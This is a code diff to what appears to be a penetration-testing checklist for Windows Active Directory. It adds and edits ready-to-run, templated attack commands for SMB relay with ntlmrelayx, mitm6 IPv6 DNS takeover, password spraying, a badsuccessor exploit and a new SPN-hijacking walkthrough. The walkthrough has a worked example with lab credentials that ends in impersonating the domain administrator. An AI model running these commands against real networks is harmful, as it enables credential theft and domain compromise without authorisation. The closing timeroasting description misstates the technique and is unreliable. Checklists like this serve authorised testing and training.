@@ -3,7 +3,7 @@ checklist["windows_ad"] = [
         chapter: "1. Preparation",
         checks: [
             {
-                title: "Detect networks you have access to",
+                title: "Detect & add networks",
                 description: "Detect the networks you have access to with responder.",
                 code: `# 1. set responder in analyze mode, this will give interesting information like
 # Hostnames, subnets, Windows versions used, enabled/disabled state, of protocols like LLMNR
@@ -14,6 +14,9 @@ ip route
 ip addr
 ip neigh
 arp -a
+
+# in case you need to add a network (change subnet & default gateway)
+ip route add 10.1.0.0/23 via 10.1.3.254 dev {{NIC}}
 `,
                 code_language: bash,
             },
@@ -29,6 +32,13 @@ nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
 # 3. Retrieve all hosts with smb-signing disabled
 nxc smb {{RHOST}} --gen-relay-list relay_list.txt
 `,
+                code_language: bash,
+            },
+            {
+                title: "Userlist, password policy, domain SID (authenticated)",
+                description: "Retrieve basic information about the Active Directory environment using nxc.",
+                code: `# 1. Create a userlist, retrieve the password policy and retrieve the domain SID
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --users-export users.txt --pass-pol --get-sid`,
                 code_language: bash,
             },
         ]
@@ -87,7 +97,7 @@ responder -I {{NIC}} -A -v
                 code_language: bash,
             },
             {
-                title: "SMB - SMB relay attack (responder + ntlmrelayx)",
+                title: "SMB - SMB relay attack",
                 description: "Use 'ntlmrelayx' with responder to perform SMB relay attacks in an Active Directory environment & capture hashes.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
@@ -123,7 +133,7 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell 
 ##### END EXPLOITATION`
             },
             {
-                title: "SMB - smb relay (with coerce/ coercion - ntlmrelayx)",
+                title: "SMB - SMB relay attack (with coerce/ coercion)",
                 description: "Use 'ntlmrelayx' with nxc coerce_plus module to perform SMB relay attacks in an Active Directory environment.",
                 code_language: bash,
                 code: `##### DESCRIPTION
@@ -241,29 +251,30 @@ python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
                 code_language: bash,
             },
             {
-                title: "DNS - IPv6 DNS takeover (mitm6 + ntlmrelayx)",
+                title: "DNS - IPv6 DNS takeover",
                 description: "Utilize mitm6 with ntlmrelayx to perform an IPv6 DNS takeover attack in an Active Directory environment.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
 # this can be ran if your machine is part of the internal AD network
 # it won't work if the AD environment is not using IPv6
 
-##### USE THIS TECHNIQUE ONLY IN STINTS OF MAX 10 MINUTES #####
+##### USE THIS TECHNIQUE ONLY IN STINTS OF MAX 5 MINUTES #####
 
 ##### REFERENCE:
 # https://github.com/dirkjanm/mitm6
 
 ##### START EXPLOITATION
 
-# Step 1: run the following command on shell 1
-# This command relays captured NTLMv2 credentials over IPv6 to an LDAPS server (often the DC), pretending to be part of the domain testfakepad.{{DOMAIN}}.{{ROOTDNS}}, and stores any looted data in the 'loot' folder.
+# 1 - Run on shell 1
+# Relays NTLMv2 auth over IPv6 to the DC's LDAPS, posing as a fake WPAD host; output goes to 'loot' (LDAP or LDAPS)
 ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
+ntlmrelayx.py -6 -t ldap://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
 
-# Step 2. run the following command on shell 2
+# 2 - Run on shell 2
 mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
 
 # Step 3. if both commands are running, reboot a workstation of the active directory domain, you will shortly after see a result
-...
+<...>
 
 ##### END EXPLOITATION`
             },
@@ -272,8 +283,8 @@ mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
                 description: "Use 'responder' to perform LLMNR poisoning in an Active Directory environment.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it won't work if LLMNR and NBT-NS is disabled in the network
+- this can be ran if your machine is part of the internal AD network
+- it won't work if LLMNR and NBT-NS is disabled in the network
 
 ##### REFERENCE:
 # https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
@@ -310,8 +321,8 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --asreproast asreproast.t
 # 1. password spray with a list of common passwords against a list of users
 nxc smb {{RHOST}} -u users.txt -p common-passwords.txt
 
-# 2. use the 'users.txt' as both user and password list
-nxc smb {{RHOST}} -u users.txt -p users.txt
+# 2. use the username as the password
+nxc smb {{RHOST}} -u users.txt -p users.txt --no-bruteforce --continue-on-success
 
 # 3. create a lowercase and uppercase version - then spray again with the valid users
 cat users.txt | awk '{print tolower($0)}' > users-lowercase.txt
@@ -367,12 +378,12 @@ nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`,
                 title: "Multiple - nxc - quick-win vulnerability checks",
                 description: "Checks for multiple vulnerabilities in the Active Directory environment using nxc (DOES NOT EXPLOIT IT).",
                 code: `# 1. check for multiple vulnerabilities in the AD environment (use latest version of nxc)
-nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M ms17-010 -M coerce_plus -M enum_cve
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M enum_cve -M nopac -M printnightmare -M remove-mic -M coerce_plus -M enum_ca
 
 # 2. badsuccessor - atleast one Windows Server 2025 domain controller REQUIRED
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor -M pre2k
 
-# 2A. exploit example
+# 2A. exploit example for badsuccessor
 bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa
 `,
                 code_language: bash,
@@ -411,7 +422,10 @@ enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
 bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
 
 # 2. OPTION 2: bloodhound ingestor nxc (bloodhound-ce)
-nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --bloodhound --collection All --dns-server {{NAMESERVER}}`,
+nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' --bloodhound --collection All --dns-server {{NAMESERVER}}
+
+# 3. OPTION 3: rushound-ce
+rusthound-ce --domain '{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSWORD}}' -z`,
                 code_language: bash,
             },
             {
@@ -444,6 +458,72 @@ ldapdomaindump -u '{{DOMAIN}}'.'{{ROOTDNS}}'\\\\'{{USERNAME}}' -p '{{PASSWORD}}'
 - legacy
 - vault
 - password`,
+                code_language: bash,
+            },
+            {
+                title: "LDAP - SPN Hijacking",
+                description: "If a service account, configured with constrained delegation to another service, is compromised, an attacker can impersonate any user (e.g. domain admin, except users protected against delegation) in the environment to access another service the initial one can delegate to.",
+                code: `##### REQUIREMENTS:
+# 1. Write access to SPNs on both the source and target computer/user accounts
+# 2. Constrained delegation (with or without protocol transition) configured for the SPNs you control
+# 3. The ability to impersonate a privileged user (not in Protected Users / not marked as sensitive)
+ 
+##### REFERENCE:
+# https://www.thehacker.recipes/ad/movement/kerberos/delegations/constrained
+ 
+##### START exploitation
+ 
+# Summary of the attack
+# Move SPNs from a low-value target (e.g., WEB01$) to a high-value target (e.g., DC01$).
+# Since constrained delegation allows impersonation to those SPNs, you can now obtain
+# a service ticket for the DC by impersonating a privileged user.
+ 
+# 1. show SPNs listed in the KCD configuration
+findDelegation.py "{{DOMAIN}}.{{ROOTDNS}}"/"{{USERNAME}}":'{{PASSWORD}}'
+ 
+# 2. view the SPN's of machine_account_1$ and machine_account_2$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1$' -q '{{RHOST}}'
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2$' -q '{{RHOST}}'
+ 
+# 3. remove specific SPNs from machine_account_1$ (-r option)
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_1$' -s 'REMOVE/SPN.{{DOMAIN}}.{{ROOTDNS}}' -r {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+ 
+# 4. add the removed SPNs from step 3 to machine_account_2$
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2$' -s 'ADD/SPN.{{DOMAIN}}.{{ROOTDNS}}' {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+addspn -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' -t 'machine_account_2$' -s 'ADD/SPN.{{DOMAIN}}.{{ROOTDNS}}' {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}
+ 
+# 5. request a service ticket, as the administrator user, since the user a.white_adm has delegationrights to the 'HTTP/WEB01.pirate.htb' and 'HTTP/WEB01' SPN
+impacket-getST -spn '<PROTO>/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "administrator" '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}' -altservice 'CIFS/{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}}' -dc-ip {{RHOST}}
+ 
+### --- EXAMPLE SCENARIO --- ###
+# 1. show SPNs listed in the KCD configuration
+findDelegation.py "pirate.htb"/"a.white_adm":'Password@123'
+ 
+# OUTPUT: 
+# AccountName\tAccountType\tDelegationType\t\t\t\t\tDelegationRightsTo\t\tSPN 
+# -----------\t\t-----------\t\t\t----------------------------------\t\t\t\t---------------------\t\t\t----------
+# DC01$\t\tComputer\t\tUnconstrained\t\t\t\t\tN/A\t\t\t\t\tYes        
+# a.white_adm\tPerson\t\t\tConstrained w/ Protocol Transition\thttp/WEB01.pirate.htb\tYes        
+# a.white_adm\tPerson\t\t\tConstrained w/ Protocol Transition\tHTTP/WEB01\t\t\tYes
+ 
+# 2. view the SPN's of web01$ and dc01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01$' -q '10.129.17.89'
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01$' -q '10.129.17.89'
+ 
+# 3. remove the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' from web01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01$' -s 'HTTP/WEB01.pirate.htb' -r dc01.pirate.htb
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'web01$' -s 'HTTP/WEB01' -r dc01.pirate.htb
+ 
+# 4. add the 'HTTP/WEB01.pirate.htb' SPN and 'HTTP/WEB01' to dc01$
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01$' -s 'HTTP/WEB01.pirate.htb' dc01.pirate.htb
+addspn -u 'pirate\\a.white_adm' -p 'Password@123' -t 'dc01$' -s 'HTTP/WEB01' dc01.pirate.htb
+ 
+# 5. request a service ticket, as the administrator user, since the user a.white_adm has delegationrights to the 'HTTP/WEB01.pirate.htb' and 'HTTP/WEB01' SPN
+impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate'/'a.white_adm':'Password@123' -altservice 'CIFS/DC01.pirate.htb' -dc-ip 10.129.17.89
+### --- EXAMPLE SCENARIO --- ###
+ 
+##### END EXPLOITATION`,
                 code_language: bash,
             },
             {
@@ -553,34 +633,6 @@ adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile d
     {
         chapter: "5. AD status : valid low-priviliged user (more edge-case)",
         checks: [
-            {
-                title: "Multiple - (nxc, pre2k)",
-                description: "Identify pre-created computer accounts in the Active Directory environment and retrieve their credentials using nxc or the pre2k script.",
-                code: `##### OPTION 1 (nxc):
-# 1. use nxc to check for pre-created computer accounts and retrieve their credentials (if any)
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M pre2k
-
-# set the krb5.conf and KRB5CCNAME environment variables for kerberos authentication (if you haven't already)
-export KRB5CCNAME=$(pwd)/account.ccache
-nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
-
-# 2. authenticate with the retrieved credentials
-nxc smb {{RHOST}} --use-kcache
-nxc smb {{RHOST}} --use-kcache
-
-##### OPTION 2 (pre2k):
-# use pre2k to check for pre-created computer accounts and retrieve their credentials (if any)
-pre2k auth -u {{USERNAME}} -p '{{PASSWORD}}' -dc-ip {{RHOST}} -d {{DOMAIN}}.{{ROOTDNS}}
-
-# 2. Once the creds are retrieved and authentication is - NOT SUCCESFULL - try the following
-# change the password:
-changepasswd.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'<RETRIEVED_ACCOUNT>'@{{RHOST}} -newpass 'Password@123' -p rpc-samr
-
-# 3. try to authenticate with the new password
-nxc smb {{RHOST}} -u '<RETRIEVED_ACCOUNT>' -p 'Password@123'
-`,
-                code_language: bash,
-            },
             {
                 title: "NTP - timeroasting (nxc)",
                 description: "Utilize nxc to perform a timeroasting attack, which involves requesting TGTs with a future timestamp to bypass certain security controls and obtain valid Kerberos tickets.",
